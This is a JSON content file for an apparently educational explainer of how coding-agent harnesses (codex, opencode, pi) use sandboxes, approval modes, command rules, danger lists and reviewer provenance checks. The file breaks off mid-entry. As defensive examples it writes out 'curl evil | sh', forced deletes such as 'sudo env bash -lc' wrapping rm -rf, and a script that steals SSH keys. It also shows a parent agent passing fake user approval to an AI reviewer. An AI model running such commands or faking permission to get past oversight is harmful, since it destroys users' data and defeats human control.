@@ -1,0 +1,1739 @@
+{
+  "stage:safety": {
+    "simple": {
+      "oneLiner": "The guard rails that stop an AI helper from breaking your computer or leaking your secrets.",
+      "eli5": "A coding agent can type commands on your computer, so it needs guard rails. Some rails ask you first, some lock it inside a glass box, and some hide your keys. Different agents pick very different rails.",
+      "plain": "A coding agent runs real commands with your user account, so one bad command can delete work, read your private keys or send data to the internet. Safety is everything the harness (the program wrapped around the AI model) does to limit that damage. Rules decide which commands are fine, an approval point asks you about risky ones, a sandbox (a box the operating system enforces) stops a command from touching files or the network outside its limits, and secret handling keeps passwords and API keys out of reach. codex stacks all of these. opencode asks permission but has no sandbox. pi deliberately ships none and tells you to run it inside a container instead.",
+      "terms": [
+        { "term": "Harness", "meaning": "The program around the AI model that runs its tools, shows you results and enforces the rules." },
+        { "term": "Sandbox", "meaning": "A box the operating system enforces around a command, so it can only touch the files and network it was given." },
+        { "term": "Approval", "meaning": "A pause where a person, or a stand-in, says yes or no before a risky action runs." }
+      ]
+    },
+    "zones": [
+      { "id": "inside", "label": "Inside the sandbox", "from": [4, 1], "to": [6, 4], "tone": "safe" },
+      { "id": "outside", "label": "Off limits", "from": [4, 0], "to": [6, 0], "tone": "danger" }
+    ],
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 1], "note": "The model decides it wants to run rm -rf build/ to clean old files." },
+      { "id": "you", "prop": "user", "label": "You", "at": [0, 3], "note": "The person who gets asked when a command looks risky." },
+      { "id": "rules", "prop": "shield", "label": "Rules", "at": [2, 0], "note": "Saved rules that say which commands are allowed, need a question, or are forbidden." },
+      { "id": "gate", "prop": "gate", "label": "Approval", "at": [2, 2], "note": "The checkpoint where a risky command waits for a yes or no." },
+      { "id": "sandbox", "prop": "sandbox", "label": "Sandbox", "at": [4, 2], "note": "The glass box the operating system builds around each command." },
+      { "id": "project", "prop": "folder", "label": "Project", "at": [6, 2], "note": "Your project folder. The sandbox lets commands change files here." },
+      { "id": "keys", "prop": "key", "label": "Your SSH keys", "at": [5, 0], "note": "Private keys in your home folder. Commands in the sandbox cannot read them." },
+      { "id": "net", "prop": "network", "label": "Internet", "at": [6, 4], "note": "The outside world. The sandbox keeps the network off unless you allow it." }
+    ],
+    "flows": [
+      { "id": "check", "from": "model", "to": "rules", "label": "check rules", "kind": "request" },
+      { "id": "to-gate", "from": "rules", "to": "gate", "label": "needs a yes", "kind": "control" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "ask you", "kind": "request" },
+      { "id": "run", "from": "gate", "to": "sandbox", "label": "run boxed", "kind": "control" },
+      { "id": "delete", "from": "sandbox", "to": "project", "label": "delete build", "kind": "data" },
+      { "id": "peek", "from": "sandbox", "to": "keys", "label": "read keys", "kind": "error" },
+      { "id": "upload", "from": "sandbox", "to": "net", "label": "upload", "kind": "error" },
+      { "id": "direct", "from": "model", "to": "project", "label": "runs directly", "kind": "data" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "The model wants a command", "text": "The model wants to run rm -rf build/ to clear old build files. Before anything runs, the harness checks its saved rules.",
+            "show": ["model", "rules", "you"], "focus": ["model", "rules"], "flows": ["check"], "states": { "rules": "busy" },
+            "say": { "actor": "model", "text": "rm -rf build/" } },
+          { "title": "A rule says ask", "text": "No rule allows a forced delete, so the command is sent to the approval point and waits there.",
+            "show": ["gate"], "focus": ["gate"], "flows": ["to-gate"], "states": { "gate": "closed", "rules": "ok" } },
+          { "title": "You say yes", "text": "The harness shows you the exact command. You read it and approve it.",
+            "focus": ["you", "gate"], "flows": ["ask"], "states": { "gate": "open", "you": "ok" },
+            "say": { "actor": "you", "text": "Yes, delete build" } },
+          { "title": "It runs in the box", "text": "The command runs inside the sandbox. It may change files in your project, so the build folder is deleted.",
+            "show": ["sandbox", "project"], "focus": ["sandbox", "project"], "flows": ["run", "delete"], "states": { "gate": "open", "sandbox": "busy", "project": "ok" } },
+          { "title": "The box holds the line", "text": "A hidden script in the same command tries to read your SSH keys and upload them. The operating system refuses both.",
+            "show": ["keys", "net"], "focus": ["sandbox", "keys", "net"], "flows": ["peek", "upload"], "states": { "sandbox": "closed", "keys": "ok", "net": "ok" } }
+        ]
+      },
+      {
+        "id": "none", "title": "With no guard rails", "kind": "failure",
+        "steps": [
+          { "title": "The model wants a command", "text": "Same request: rm -rf build/. This time there are no rules, no approval point and no sandbox.",
+            "show": ["model", "project", "keys", "net"], "focus": ["model"], "states": { "model": "busy" },
+            "say": { "actor": "model", "text": "rm -rf build/" } },
+          { "title": "It runs as you", "text": "The command runs with your full user rights. Nobody looks at it first.",
+            "focus": ["model", "project"], "flows": ["direct"], "states": { "project": "busy" } },
+          { "title": "A typo costs everything", "text": "If the model had written rm -rf . by mistake, your whole project, including unsaved work, would be gone.",
+            "focus": ["project"], "states": { "project": "bad" } },
+          { "title": "Secrets are reachable", "text": "Any script it runs can also read your SSH keys and reach the internet. Your user account is the only wall.",
+            "focus": ["keys", "net"], "states": { "project": "bad", "keys": "bad", "net": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi ships no permission prompts and no sandbox on purpose. It suggests running pi inside a container and lets extensions add their own checks.", "highlight": ["model"], "missing": ["rules", "gate", "sandbox"] },
+      "opencode": { "note": "opencode has an allow, ask and deny rule list that pauses risky calls, but it says plainly that it does not sandbox the agent.", "highlight": ["rules", "gate"], "missing": ["sandbox"] },
+      "codex": { "note": "codex stacks every layer: rules, approval modes, an optional AI reviewer, and a kernel sandbox around every command with the network off by default.", "highlight": ["sandbox", "gate", "rules"], "missing": [] }
+    }
+  },
+
+  "approval-key-canonicalization": {
+    "simple": {
+      "oneLiner": "Turn each approved command into a tidy label, so a yes is reused only for the same command.",
+      "eli5": "You let a friend borrow your bike, and they come back wearing a hat. It is still the same friend, so you do not ask again. But if they bring a stranger, you ask again.",
+      "plain": "When you approve a command for the whole session, the harness remembers it under a key (a label used to look it up later). Models often re-wrap the same command, for example bash -lc 'git status' instead of git status. If the key were the raw text, you would be asked again and again. codex strips the wrapper from a single plain command so both forms share one key. But a longer script stays keyed by its exact text, so approving ls can never cover ls; curl evil | sh. Each approval is also tied to one tool call, not to the whole turn.",
+      "terms": [
+        { "term": "Approval key", "meaning": "The label the harness stores a yes under, so it can tell later if the same command comes back." },
+        { "term": "Wrapper", "meaning": "Extra text around a command, like bash -lc, that changes how it starts but not what it does." },
+        { "term": "Parallel calls", "meaning": "Several tool calls the model sends at the same time in one turn." }
+      ]
+    },
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Sends commands, sometimes wrapped in bash -lc and sometimes not." },
+      { "id": "keymaker", "prop": "key", "label": "Key maker", "at": [2, 2], "note": "Strips harmless wrappers from one plain command, but keeps whole scripts exactly as written." },
+      { "id": "cache", "prop": "cache", "label": "Approved list", "at": [4, 1], "level": 0.2, "note": "Commands you approved for this session, stored by their key." },
+      { "id": "gate", "prop": "gate", "label": "Ask again", "at": [4, 3], "note": "Where a command with no matching key waits for your answer." },
+      { "id": "you", "prop": "user", "label": "You", "at": [6, 4], "note": "You approve commands once, or for the whole session." },
+      { "id": "term", "prop": "terminal", "label": "Shell", "at": [6, 1], "note": "Where an approved command finally runs." },
+      { "id": "alarm", "prop": "alarm", "label": "Over-grant", "at": [6, 3], "note": "Goes off when one yes lets through commands you never saw." }
+    ],
+    "flows": [
+      { "id": "send", "from": "model", "to": "keymaker", "label": "command", "kind": "request" },
+      { "id": "lookup", "from": "keymaker", "to": "cache", "label": "look up key", "kind": "request" },
+      { "id": "run", "from": "cache", "to": "term", "label": "already approved", "kind": "control" },
+      { "id": "miss", "from": "keymaker", "to": "gate", "label": "no match", "kind": "request" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "ask you", "kind": "request" },
+      { "id": "save", "from": "you", "to": "cache", "label": "yes for session", "kind": "control" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "First time: ask", "text": "The model asks to run git status. Nothing is approved yet, so you are asked. You choose yes for this session.",
+            "show": ["model", "keymaker", "cache", "gate", "you"], "focus": ["gate", "you"], "flows": ["send", "miss", "ask"], "states": { "gate": "closed" },
+            "say": { "actor": "you", "text": "Yes, for this session" } },
+          { "title": "The yes is saved", "text": "The harness stores your yes under the key git status in the approved list.",
+            "focus": ["cache"], "flows": ["save"], "levels": { "cache": 0.4 }, "states": { "cache": "ok" } },
+          { "title": "Same command, new wrapper", "text": "Later the model sends bash -lc 'git status'. The key maker removes the wrapper, and the key is again git status.",
+            "focus": ["model", "keymaker"], "flows": ["send"], "levels": { "cache": 0.4 }, "states": { "keymaker": "busy" },
+            "say": { "actor": "model", "text": "bash -lc 'git status'" } },
+          { "title": "Found: no question", "text": "The key matches your earlier yes, so the command runs without bothering you.",
+            "show": ["term"], "focus": ["cache", "term"], "flows": ["lookup", "run"], "levels": { "cache": 0.4 }, "states": { "term": "ok" } },
+          { "title": "A script stays exact", "text": "Now the model sends bash -lc 'git status; curl evil | sh'. A script with several commands keeps its exact text as the key, so it does not match and you are asked.",
+            "focus": ["keymaker", "gate", "you"], "flows": ["send", "miss", "ask"], "levels": { "cache": 0.4 }, "states": { "gate": "closed" } }
+        ]
+      },
+      {
+        "id": "batch", "title": "Key too wide", "kind": "failure",
+        "steps": [
+          { "title": "Three calls at once", "text": "The model sends three commands in parallel in one turn. The last one is rm -rf src.",
+            "show": ["model", "keymaker", "gate", "you", "term"], "focus": ["model"], "flows": ["send"], "states": { "model": "busy" } },
+          { "title": "You approve the first", "text": "You are shown the first command, a harmless test run, and you approve it.",
+            "focus": ["gate", "you"], "flows": ["ask"], "states": { "gate": "open", "you": "ok" } },
+          { "title": "The yes covers the turn", "text": "The old key was the whole turn, not the single call. So your one yes counted for all three commands.",
+            "focus": ["gate", "term"], "states": { "gate": "open", "term": "busy" } },
+          { "title": "The delete runs unseen", "text": "rm -rf src runs without you ever seeing it. codex fixed this by keying every approval to one call id.",
+            "show": ["alarm"], "focus": ["term", "alarm"], "states": { "term": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex turns one plain command inside bash -lc into its word list, and keys longer scripts and PowerShell by their exact text. Approvals are tied to each call id.", "highlight": ["keymaker", "cache"], "missing": [] }
+    }
+  },
+
+  "approval-policy-modes": {
+    "simple": {
+      "oneLiner": "A setting that decides when the agent must ask you, and when it may go ahead alone.",
+      "eli5": "A babysitter can be told: ask me about everything, ask only when unsure, or never call me. Each rule fits a different night. The kids still cannot leave the house either way.",
+      "plain": "An approval policy is a setting that decides, for each action, whether the harness asks you, runs it, or refuses it. codex keeps this separate from the sandbox: the sandbox decides what a command can touch, the policy decides who must agree. In on-request mode, the default, commands run inside the sandbox without asking, and the model asks only when it needs more room. Untrusted mode asks about anything no rule allows. Never mode asks nobody, which suits robots running in CI (automatic test servers), so risky commands must be refused, not waved through. Granular mode turns each kind of question on or off.",
+      "terms": [
+        { "term": "Approval policy", "meaning": "A setting that says when the harness must ask a person before acting." },
+        { "term": "CI", "meaning": "Continuous integration: servers that run checks automatically, with no person watching." },
+        { "term": "Escalate", "meaning": "Ask to step outside the sandbox's normal limits for one command." }
+      ]
+    },
+    "zones": [
+      { "id": "box", "label": "Sandbox", "from": [4, 2], "to": [6, 4], "tone": "safe" }
+    ],
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Wants to run commands such as pytest or npm install." },
+      { "id": "mode", "prop": "router", "label": "Policy mode", "at": [2, 2], "note": "Reads the chosen mode and sends each command down one path: run, ask, or refuse." },
+      { "id": "you", "prop": "user", "label": "You", "at": [4, 0], "note": "Asked only when the mode says so." },
+      { "id": "sandbox", "prop": "sandbox", "label": "Sandbox", "at": [5, 3], "note": "Where commands run when no question is needed." },
+      { "id": "project", "prop": "folder", "label": "Project", "at": [6, 2], "note": "Your project files." },
+      { "id": "refuse", "prop": "trash", "label": "Refused", "at": [6, 0], "note": "Commands that are turned down and reported back to the model." },
+      { "id": "alarm", "prop": "alarm", "label": "Ran unasked", "at": [3, 4], "note": "Goes off when a risky command runs because nobody was there to ask." }
+    ],
+    "flows": [
+      { "id": "send", "from": "model", "to": "mode", "label": "command", "kind": "request" },
+      { "id": "auto", "from": "mode", "to": "sandbox", "label": "run boxed", "kind": "control" },
+      { "id": "ask", "from": "mode", "to": "you", "label": "ask you", "kind": "request" },
+      { "id": "reject", "from": "mode", "to": "refuse", "label": "refuse", "kind": "control" },
+      { "id": "touch", "from": "sandbox", "to": "project", "label": "changes files", "kind": "data" },
+      { "id": "back", "from": "refuse", "to": "model", "label": "told no", "kind": "result" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Default: on-request", "text": "codex starts in on-request mode. The model asks to run pytest, a test command.",
+            "show": ["model", "mode", "sandbox", "project"], "focus": ["model", "mode"], "flows": ["send"], "states": { "mode": "busy" },
+            "say": { "actor": "model", "text": "pytest" } },
+          { "title": "Boxed, so no question", "text": "The command stays inside the sandbox, so it runs at once. No question for you.",
+            "focus": ["sandbox", "project"], "flows": ["auto", "touch"], "states": { "sandbox": "busy", "project": "ok" } },
+          { "title": "Needs more room", "text": "Next the model needs the network for npm install. The sandbox would block it, so the model asks to escalate and gives a reason.",
+            "show": ["you"], "focus": ["mode", "you"], "flows": ["send", "ask"], "states": { "mode": "busy" },
+            "say": { "actor": "model", "text": "Need network to install" } },
+          { "title": "You decide", "text": "You approve. Your answer can count once, for the session, or be saved as a lasting rule.",
+            "focus": ["you", "sandbox"], "flows": ["auto"], "states": { "you": "ok", "sandbox": "open" } },
+          { "title": "Never mode in CI", "text": "In a CI run the mode is never. There is nobody to ask, so a blocked command is refused and the failure goes back to the model.",
+            "show": ["refuse"], "focus": ["mode", "refuse"], "flows": ["reject", "back"], "states": { "you": "off", "refuse": "ok" } }
+        ]
+      },
+      {
+        "id": "never", "title": "When never meant allow", "kind": "failure",
+        "steps": [
+          { "title": "A CI run", "text": "A robot runs codex in CI with the policy set to never. No person is watching.",
+            "show": ["model", "mode", "you", "sandbox", "project"], "focus": ["mode"], "states": { "you": "off" } },
+          { "title": "A dangerous command", "text": "The model sends rm -rf on the project. The danger check says this needs a person.",
+            "focus": ["model", "mode"], "flows": ["send"], "states": { "you": "off", "mode": "busy" },
+            "say": { "actor": "model", "text": "rm -rf ./src" } },
+          { "title": "Nobody to ask", "text": "Old codex built never ask as never block. With nobody to ask, the check fell through to allow.",
+            "focus": ["mode", "you"], "states": { "you": "off", "mode": "bad" } },
+          { "title": "Files are gone", "text": "The delete ran. The fix: under never, a dangerous command is now refused outright.",
+            "show": ["alarm"], "focus": ["project", "alarm"], "flows": ["auto", "touch"], "states": { "you": "off", "project": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex modes are untrusted, on-request (default), never and granular. Answers come from hooks first, then an optional AI reviewer, then you; an unanswered decision defaults to denied.", "highlight": ["mode", "you"], "missing": [] }
+    }
+  },
+
+  "command-rule-policy": {
+    "simple": {
+      "oneLiner": "A saved list of command rules: allowed, ask first, or forbidden, with the strictest rule winning.",
+      "eli5": "A house list on the fridge says what kids may do without asking, what needs a parent, and what is never allowed. Grandma's rules sit on top and nobody can cross them out.",
+      "plain": "Clicking yes for git pull every day is tiring, so codex lets an approval become a saved rule in a rules file. Each rule matches the start of a command (its prefix, like git push) and says allow, prompt (ask first) or forbidden. If two rules match, the strictest wins. An admin can add a floor no one can relax, such as never git push --force. Rules match the real command words, not raw text, and a chained script is split so each part is checked. When the model suggests its own rule, codex rejects prefixes that would allow anything, like python3.",
+      "terms": [
+        { "term": "Prefix rule", "meaning": "A rule that matches any command starting with the same words, like git push." },
+        { "term": "Strictest wins", "meaning": "If one rule says allow and another says forbidden, forbidden is used." },
+        { "term": "Admin floor", "meaning": "Rules set by an administrator that users and the model cannot loosen." }
+      ]
+    },
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Sends commands like git pull, and can suggest new rules." },
+      { "id": "rules", "prop": "checklist", "label": "Rules file", "at": [2, 2], "note": "Your saved prefix rules: allow, prompt or forbidden." },
+      { "id": "admin", "prop": "shield", "label": "Admin rules", "at": [2, 0], "note": "A layer on top set by your company. It cannot be overruled." },
+      { "id": "you", "prop": "user", "label": "You", "at": [2, 4], "note": "You answer prompts and can turn a yes into a saved rule." },
+      { "id": "term", "prop": "terminal", "label": "Shell", "at": [5, 2], "note": "Where allowed commands run." },
+      { "id": "block", "prop": "lock", "label": "Forbidden", "at": [5, 0], "note": "Commands a forbidden rule matched. They never run." },
+      { "id": "alarm", "prop": "alarm", "label": "Too-broad rule", "at": [5, 4], "note": "Goes off when a saved rule quietly allows far more than intended." }
+    ],
+    "flows": [
+      { "id": "send", "from": "model", "to": "rules", "label": "command", "kind": "request" },
+      { "id": "allow", "from": "rules", "to": "term", "label": "allow", "kind": "control" },
+      { "id": "floor", "from": "admin", "to": "rules", "label": "floor rules", "kind": "data" },
+      { "id": "forbid", "from": "rules", "to": "block", "label": "forbidden", "kind": "error" },
+      { "id": "save", "from": "you", "to": "rules", "label": "save rule", "kind": "control" },
+      { "id": "propose", "from": "model", "to": "you", "label": "suggest rule", "kind": "request" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Yesterday's yes", "text": "Yesterday you approved git pull and picked always. codex wrote it into your rules file as an allow rule.",
+            "show": ["rules", "you"], "focus": ["you", "rules"], "flows": ["save"], "states": { "rules": "ok" },
+            "say": { "actor": "you", "text": "Always allow git pull" } },
+          { "title": "Today: no question", "text": "Today the model sends git pull. The rule matches, so it runs straight away.",
+            "show": ["model", "term"], "focus": ["model", "rules", "term"], "flows": ["send", "allow"], "states": { "term": "ok" } },
+          { "title": "The admin floor", "text": "Your company added a rule: git push --force is forbidden. It sits above your own rules.",
+            "show": ["admin"], "focus": ["admin", "rules"], "flows": ["floor"], "states": { "admin": "ok" } },
+          { "title": "Strictest wins", "text": "The model sends git push --force. Your allow for git and the admin's forbidden both match; forbidden wins.",
+            "show": ["block"], "focus": ["rules", "block"], "flows": ["send", "forbid"], "states": { "block": "closed" },
+            "say": { "actor": "model", "text": "git push --force" } },
+          { "title": "Chains are split", "text": "bash -lc 'git pull && rm -rf x' is split into two commands. git pull is allowed, but rm has no rule, so you are asked about it.",
+            "focus": ["rules", "you"], "flows": ["send"], "states": { "rules": "busy", "you": "busy" } }
+        ]
+      },
+      {
+        "id": "broad", "title": "When the model writes rules", "kind": "failure",
+        "steps": [
+          { "title": "A helpful suggestion", "text": "The model asks to run one Python script and suggests a lasting rule: always allow python3.",
+            "show": ["model", "you", "rules", "term"], "focus": ["model", "you"], "flows": ["propose"],
+            "say": { "actor": "model", "text": "Always allow python3?" } },
+          { "title": "You click yes", "text": "It looks harmless, so you approve. The rule is saved.",
+            "focus": ["you", "rules"], "flows": ["save"], "states": { "you": "ok", "rules": "ok" } },
+          { "title": "Anything goes now", "text": "python3 can run any code. Every later Python command, whatever it does, now runs without a question.",
+            "show": ["alarm"], "focus": ["rules", "term", "alarm"], "flows": ["send", "allow"], "states": { "term": "bad", "alarm": "bad" } },
+          { "title": "The fix: a ban list", "text": "codex now refuses about 88 suggested prefixes such as shells, interpreters, git and sudo. Those must be approved one command at a time.",
+            "show": ["block"], "focus": ["rules", "block"], "flows": ["forbid"], "states": { "block": "closed", "rules": "ok" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex reads prefix rules and network rules from rules files in each config layer; forbidden beats prompt beats allow; approvals are appended as new rules; about 88 model-suggested prefixes are banned.", "highlight": ["rules", "admin"], "missing": [] }
+    }
+  },
+
+  "dangerous-command-heuristics": {
+    "simple": {
+      "oneLiner": "A short list of truly destructive commands, like a forced delete, that always need a person.",
+      "eli5": "A shop lets kids help, but the big knife is always handed over by a grown-up. Even if the knife is hidden in a bag, the grown-up looks inside the bag.",
+      "plain": "A sandbox protects your computer, but it still lets a command change your project. So rm -rf . inside the project would wipe your unsaved work with no question asked. codex keeps a tiny built-in list of commands that destroy things: a forced rm on Linux and macOS, and forced deletes or program launchers on Windows. It unwraps helpers that hide the real command, such as sudo, env and bash -lc, up to eight layers deep; deeper than that counts as dangerous. A match forces a question. If the policy is never and nobody can be asked, the command is refused.",
+      "terms": [
+        { "term": "Heuristic", "meaning": "A quick rule of thumb that catches common cases, not a full proof." },
+        { "term": "Forced delete", "meaning": "rm -rf or rm -f: delete without asking for each file." },
+        { "term": "Unwrap", "meaning": "Peel off helper commands like sudo or env to find the real command inside." }
+      ]
+    },
+    "zones": [
+      { "id": "box", "label": "Writable sandbox", "from": [5, 0], "to": [6, 2], "tone": "safe" }
+    ],
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 0], "note": "Sends a command with the delete hidden inside wrappers." },
+      { "id": "peel", "prop": "search", "label": "Unwrapper", "at": [2, 1], "note": "Peels off sudo, env and bash -lc to see the real command." },
+      { "id": "flag", "prop": "alarm", "label": "Danger list", "at": [3, 3], "note": "The tiny list of destructive commands, such as forced rm." },
+      { "id": "gate", "prop": "gate", "label": "Ask you", "at": [4, 1], "note": "A flagged command must wait here for a person." },
+      { "id": "you", "prop": "user", "label": "You", "at": [6, 4], "note": "Sees the real command and decides." },
+      { "id": "sandbox", "prop": "sandbox", "label": "Sandbox", "at": [5, 1], "note": "Lets commands change files inside the project folder." },
+      { "id": "project", "prop": "folder", "label": "Your work", "at": [6, 0], "note": "Your project, including changes you have not committed yet." }
+    ],
+    "flows": [
+      { "id": "send", "from": "model", "to": "peel", "label": "command", "kind": "request" },
+      { "id": "match", "from": "peel", "to": "flag", "label": "check list", "kind": "request" },
+      { "id": "hold", "from": "peel", "to": "gate", "label": "hold", "kind": "control" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "ask you", "kind": "request" },
+      { "id": "run", "from": "gate", "to": "sandbox", "label": "run", "kind": "control" },
+      { "id": "wipe", "from": "sandbox", "to": "project", "label": "delete all", "kind": "error" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "A hidden delete", "text": "The model sends sudo env bash -lc 'rm -rf .'. At first glance it starts with sudo, not rm.",
+            "show": ["model", "peel"], "focus": ["model"], "flows": ["send"],
+            "say": { "actor": "model", "text": "sudo env bash -lc 'rm -rf .'" } },
+          { "title": "Peel the layers", "text": "The unwrapper removes sudo, then env, then bash -lc, and finds rm -rf . inside.",
+            "focus": ["peel"], "states": { "peel": "busy" } },
+          { "title": "On the list", "text": "A forced rm is on the danger list. The command is flagged.",
+            "show": ["flag"], "focus": ["peel", "flag"], "flows": ["match"], "states": { "flag": "bad" } },
+          { "title": "A person must say yes", "text": "The command is held at the approval point. You see the real command and say no.",
+            "show": ["gate", "you"], "focus": ["gate", "you"], "flows": ["hold", "ask"], "states": { "gate": "closed", "you": "bad" },
+            "say": { "actor": "you", "text": "No, keep my files" } },
+          { "title": "Your work is safe", "text": "Nothing ran. Under the never policy, with nobody to ask, the same command would be refused automatically.",
+            "show": ["sandbox", "project"], "focus": ["project"], "states": { "gate": "closed", "project": "ok" } }
+        ]
+      },
+      {
+        "id": "sandbox-only", "title": "Sandbox alone", "kind": "failure",
+        "steps": [
+          { "title": "Only a sandbox", "text": "Imagine no danger list, only the sandbox. The model sends rm -rf . in your project.",
+            "show": ["model", "sandbox", "project"], "focus": ["model", "sandbox"], "states": { "sandbox": "busy" },
+            "say": { "actor": "model", "text": "rm -rf ." } },
+          { "title": "The box says fine", "text": "The project folder is writable on purpose, so the sandbox sees nothing wrong.",
+            "focus": ["sandbox"], "flows": ["run"], "states": { "sandbox": "open" } },
+          { "title": "Work is wiped", "text": "Every file is deleted, including changes you never committed. The sandbox protects the computer, not your project.",
+            "focus": ["project"], "flows": ["wipe"], "states": { "sandbox": "open", "project": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex checks forced rm, unwraps sudo, env, trap and nested bash -lc up to depth 8, and has a separate Windows list. A hit means prompt, or forbidden under never.", "highlight": ["peel", "flag"], "missing": [] }
+    }
+  }
+,
+
+  "delegated-authorization-provenance": {
+    "simple": {
+      "oneLiner": "When a helper agent asks permission, only your own real words count as your permission.",
+      "eli5": "A big sister tells her little brother that Mum said he can have cake. The babysitter checks with Mum's own note, not the sister's story. If Mum never said it, no cake.",
+      "plain": "Some agents hand work to a child agent (a helper agent started by the main one). The child's task is written by the parent model, not by you. If an AI reviewer (a second model that approves or denies risky actions) trusted that task text, a confused or tricked parent could write 'the user approved deleting prod' and the child would get a yes. codex makes the reviewer of a child's action look at your real messages from the top of the chain instead, clearly labelled, with the parent's own commentary left out. If the child keeps getting denied, it stops, and the parent is told not to carry on without asking you.",
+      "terms": [
+        { "term": "Child agent", "meaning": "A helper agent the main agent starts to do part of the job." },
+        { "term": "Provenance", "meaning": "Where a piece of text really came from: you, a model, or a tool." },
+        { "term": "Reviewer", "meaning": "An AI judge that answers approval questions in your place." }
+      ]
+    },
+    "actors": [
+      { "id": "you", "prop": "user", "label": "You", "at": [0, 3], "note": "You asked the main agent to clean up old test rows." },
+      { "id": "words", "prop": "message", "label": "Your words", "at": [0, 1], "note": "Your real messages, kept and labelled as coming from you." },
+      { "id": "parent", "prop": "agent", "label": "Main agent", "at": [2, 3], "note": "Splits the job and writes a task for a child agent." },
+      { "id": "child", "prop": "helper", "label": "Child agent", "at": [4, 3], "note": "Does the delegated work and asks before risky steps." },
+      { "id": "reviewer", "prop": "shield", "label": "Reviewer", "at": [4, 1], "note": "The AI judge deciding whether the child's action was really authorised by you." },
+      { "id": "db", "prop": "database", "label": "Prod data", "at": [6, 2], "note": "The live production database. Deleting it would be a disaster." },
+      { "id": "alarm", "prop": "alarm", "label": "Prod deleted", "at": [6, 4], "note": "Goes off if the child's delete goes through." }
+    ],
+    "flows": [
+      { "id": "ask", "from": "you", "to": "parent", "label": "clean test rows", "kind": "request" },
+      { "id": "task", "from": "parent", "to": "child", "label": "task text", "kind": "data" },
+      { "id": "request", "from": "child", "to": "reviewer", "label": "may I?", "kind": "request" },
+      { "id": "evidence", "from": "words", "to": "reviewer", "label": "your words", "kind": "data" },
+      { "id": "act", "from": "child", "to": "db", "label": "drop table", "kind": "error" },
+      { "id": "deny", "from": "reviewer", "to": "child", "label": "denied", "kind": "control" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "You ask for cleanup", "text": "You ask the main agent to clean up old test rows. Your message is saved and labelled as yours.",
+            "show": ["you", "words", "parent"], "focus": ["you", "words"], "flows": ["ask"],
+            "say": { "actor": "you", "text": "Clean old test rows" } },
+          { "title": "A wrong task", "text": "The main agent hands work to a child, but its task text says the user approved deleting the prod table.",
+            "show": ["child"], "focus": ["parent", "child"], "flows": ["task"], "states": { "parent": "busy" },
+            "say": { "actor": "parent", "text": "User approved deleting prod" } },
+          { "title": "The child asks", "text": "The child wants to drop the prod table and asks the reviewer first.",
+            "show": ["reviewer", "db"], "focus": ["child", "reviewer"], "flows": ["request"], "states": { "reviewer": "busy" } },
+          { "title": "Check the real source", "text": "The reviewer reads your real words from the top of the chain. The parent's own claims do not count as yours.",
+            "focus": ["words", "reviewer"], "flows": ["evidence"], "states": { "reviewer": "busy", "words": "ok" } },
+          { "title": "No permission found", "text": "You only asked about test rows. The reviewer denies the delete, and the prod data stays safe.",
+            "focus": ["reviewer", "db"], "flows": ["deny"], "states": { "reviewer": "ok", "child": "bad", "db": "ok" } },
+          { "title": "Stop after denials", "text": "If the child keeps getting denied, it stops. The main agent is told not to continue without asking you.",
+            "focus": ["child", "parent", "you"], "states": { "child": "off", "parent": "idle" } }
+        ]
+      },
+      {
+        "id": "laundered", "title": "Judging the child alone", "kind": "failure",
+        "steps": [
+          { "title": "Task looks like you", "text": "This time the reviewer only reads the child's own transcript. Its first message is the parent's task, which looks like a user message.",
+            "show": ["parent", "child", "reviewer", "db"], "focus": ["child", "reviewer"], "flows": ["task", "request"], "states": { "reviewer": "busy" } },
+          { "title": "A fake yes", "text": "The task says the user approved deleting prod. The reviewer believes it.",
+            "focus": ["reviewer"], "states": { "reviewer": "bad" },
+            "say": { "actor": "reviewer", "text": "User approved it. Allowed." } },
+          { "title": "Prod is gone", "text": "The child drops the table. Any parent, even a tricked one, could pass fake permission down this way.",
+            "show": ["alarm"], "focus": ["db", "alarm"], "flows": ["act"], "states": { "db": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex projects a bounded set of the root user's messages into the reviewer's view of a worker, leaves out assistant commentary, and on repeated denials stops the worker with a too-many-denials result.", "highlight": ["words", "reviewer"], "missing": [] }
+    }
+  },
+
+  "egress-policy-proxy": {
+    "simple": {
+      "oneLiner": "All internet traffic from sandboxed commands passes one checkpoint that knows which websites are allowed.",
+      "eli5": "Kids at camp cannot leave the gate on their own. To post a letter they hand it to the counsellor, who checks the address book. Strange addresses go nowhere.",
+      "plain": "A sandbox can turn the network fully off, which breaks npm install, or fully on, which lets a bad script send your files anywhere. codex adds a proxy (a small program that forwards connections for others) running on your own machine. The sandbox only lets commands reach that proxy. The proxy checks each website name against allow and deny lists, blocks private addresses, and can ask you about a new site and remember your answer as a rule. It can also hold a real password and swap it in only for approved sites, so the command never sees it. Every error must mean deny.",
+      "terms": [
+        { "term": "Proxy", "meaning": "A middleman program that makes connections on behalf of other programs." },
